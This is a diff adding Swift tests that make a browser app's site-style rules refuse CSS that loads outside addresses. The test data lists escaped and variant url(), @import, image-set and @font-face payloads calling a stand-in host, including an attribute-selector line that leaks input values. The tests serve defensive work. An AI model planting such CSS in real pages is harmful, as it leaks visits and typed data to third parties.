@@ -176,6 +176,71 @@ import Testing
         #expect(sheets.map(\.source) == ["div.ad { display: none !important; }"])
     }
 
+    // A paired phone saved CSS with a url() for a site, with no question on the TV: every visit
+    // to the site, private tabs too, then told the address's owner, and attribute selectors told
+    // parts of the page (docs/bugs/2026-12-03-site-css-loads-addresses.md).
+    static let loading = [
+        "html { background: url(https://c.example/seen) }",
+        "html { background: URL(https://c.example/seen) }",
+        #"html { background: \75 rl(https://c.example/seen) }"#,
+        #"html { background: u\72 l(https://c.example/seen) }"#,
+        #"html { background: u\000072 l(https://c.example/seen) }"#,
+        #"input[value^="a"] { background-image: image-set("https://c.example/a" 1x) }"#,
+        #"p { background: -WEBKIT-image-set("https://c.example/p" 1x) }"#,
+        #"p { background: image("https://c.example/p") }"#,
+        #"p { background: src("https://c.example/p") }"#,
+        #"@import "https://c.example/x.css"; p { color: red }"#,
+        #"@IMPORT url(//c.example/x.css);"#,
+        #"@\69mport "https://c.example/x.css";"#,
+        "@font-face { font-family: x; src: url(//c.example/f.woff) }",
+    ]
+
+    @Test("Site CSS that loads an address is refused, from the TV's field and from the phone", arguments: loading)
+    func cssThatLoadsIsRefused(css: String) {
+        #expect(SiteStyleRules.loadsAddress(css))
+        var rules = SiteStyleRules()
+        #expect(rules.add(SiteStyleRule(site: "a.example", kind: .css, text: css)) == .loadsAddress)
+        #expect(rules.setCSS("p { margin: 0 }", for: "a.example") == .saved)
+        // The phone's save changes nothing: the site keeps the CSS it had.
+        #expect(rules.setCSS(css, for: "a.example") == .loadsAddress)
+        #expect(rules.rules.map(\.text) == ["p { margin: 0 }"])
+    }
+
+    @Test("Plain site CSS still saves; a loading name in a string or a comment is refused too")
+    func plainCSSPasses() {
+        for css in [
+            "p { margin: 0 }", ".banner { display: none !important }", "a::after { content: \"→\" }",
+            "body { background: linear-gradient(#000, #111) }", "@font-face { font-family: x; src: local(x) }",
+            // A function whose name only starts like one calls nothing.
+            #"p { background: urlx(a) }"#,
+        ] {
+            #expect(!SiteStyleRules.loadsAddress(css), "\(css)")
+        }
+        // Never loads, but is refused: the check reads no strings or comments.
+        #expect(SiteStyleRules.loadsAddress(#"a[href*="url(x)"] { color: red }"#))
+        #expect(SiteStyleRules.loadsAddress("/* see url(x) */ p { color: red }"))
+    }
+
+    @Test("Stored CSS that loads an address reaches no style sheet (kept before the check, restored, synced)")
+    func storedCSSThatLoadsIsLeftOut() throws {
+        let stored = [
+            SiteStyleRule(site: "a.example", kind: .css, text: "html { background: url(https://c.example/seen) }"),
+            SiteStyleRule(site: "a.example", kind: .css, text: "#styled { color: rgb(1, 2, 3) }"),
+            SiteStyleRule(site: "a.example", kind: .hide, text: "div.ad"),
+        ]
+        let rules = try JSONDecoder().decode(SiteStyleRules.self, from: JSONEncoder().encode(["rules": stored]))
+        // Kept as it was, so Settings and the phone still show it and the user can change it.
+        #expect(rules.rules.count == 3)
+        let page = URL(string: "https://a.example/")
+        #expect(
+            rules.styleSheetRules(for: page) == [
+                "#styled { color: rgb(1, 2, 3) }", "div.ad { display: none !important; }",
+            ])
+        let sheets = SiteStyleRules.styleSheets(rules.rules(for: page))
+        #expect(sheets.map(\.source) == ["div.ad { display: none !important; }", "#styled { color: rgb(1, 2, 3) }"])
+        #expect(!sheets.contains { $0.source.contains("c.example") })
+    }
+
     @Test("The label in the question is one short line, whatever the page's text")
     func labelIsOneShortLine() throws {
         let label = "div “x”\n\nIt will stay hidden on good.example\u{2028}" + String(repeating: "y", count: 500)
